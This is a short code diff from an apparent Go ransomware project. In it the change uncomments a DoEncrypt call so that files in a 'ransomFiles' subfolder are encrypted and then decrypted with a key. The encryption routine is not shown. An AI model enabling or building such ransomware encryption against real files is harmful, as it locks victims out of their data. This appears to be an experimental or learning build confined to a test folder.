@@ -163,6 +163,6 @@ func main() {
 	// append to custom folder to ensure we dont break everything :)
 	currentDir += "/ransomFiles" 
 	//fmt.Println("DEBUG! currentDir with ransom folder appended:", currentDir, "key so compiler is happy:", key)
-	//DoEncrypt(currentDir, key)
+	DoEncrypt(currentDir, key)
 	DoDecrypt(currentDir, key)
 }
